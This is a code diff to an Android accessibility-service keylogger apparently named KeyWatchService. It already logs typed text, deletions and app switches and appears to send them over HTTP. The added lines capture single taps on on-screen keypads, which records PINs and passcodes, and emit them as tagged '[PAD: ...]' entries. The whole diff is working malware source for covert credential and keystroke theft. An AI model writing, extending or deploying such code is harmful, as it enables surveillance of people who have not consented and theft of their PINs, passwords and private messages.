@@ -6,12 +6,19 @@ import java.io.OutputStreamWriter
 import java.net.HttpURLConnection
 import java.net.URL
 import java.util.concurrent.Executors
+import java.util.concurrent.ScheduledFuture
+import java.util.concurrent.TimeUnit
 
 class KeyWatchService : AccessibilityService() {
 
     private val pool = Executors.newSingleThreadExecutor()
+    private val scheduler = Executors.newSingleThreadScheduledExecutor()
     private val lastText = HashMap<String, String>()
     private var lastWindow = ""
+
+    private val pad = StringBuilder()
+    private var padPkg = ""
+    private var padTask: ScheduledFuture<*>? = null
 
     private val url: String
         get() {
@@ -35,6 +42,7 @@ class KeyWatchService : AccessibilityService() {
         if (pkg == lastWindow) return
         lastWindow = pkg
         lastText.clear()
+        flushPad()
         send("\n\n[APP: ${appLabel(pkg)}]\n")
     }
 
@@ -56,10 +64,12 @@ class KeyWatchService : AccessibilityService() {
         lastText[key] = now
 
         if (now.length > before.length && now.startsWith(before)) {
+            flushPad()
             send(now.substring(before.length))
         } else if (now.length < before.length && before.startsWith(now)) {
             send("<BS>".repeat(before.length - now.length))
         } else {
+            flushPad()
             send(" [=$now] ")
         }
     }
@@ -69,7 +79,26 @@ class KeyWatchService : AccessibilityService() {
         val t = (src.text ?: src.contentDescription)?.toString()?.trim() ?: return
         if (t.length != 1) return
         if (!t[0].isLetterOrDigit() && t[0] !in ".,-+/=%") return
-        send(t)
+        padTap(t[0], e.packageName?.toString() ?: "")
+    }
+
+    private fun padTap(ch: Char, pkg: String) {
+        synchronized(pad) {
+            if (pad.isNotEmpty() && pkg != padPkg) flushPad()
+            padPkg = pkg
+            pad.append(ch)
+            padTask?.cancel(false)
+            padTask = scheduler.schedule({ flushPad() }, 1200, TimeUnit.MILLISECONDS)
+        }
+    }
+
+    private fun flushPad() {
+        synchronized(pad) {
+            if (pad.isEmpty()) return
+            val s = pad.toString()
+            pad.setLength(0)
+            send("\n[PAD: $s]\n")
+        }
     }
 
     private fun send(text: String) {
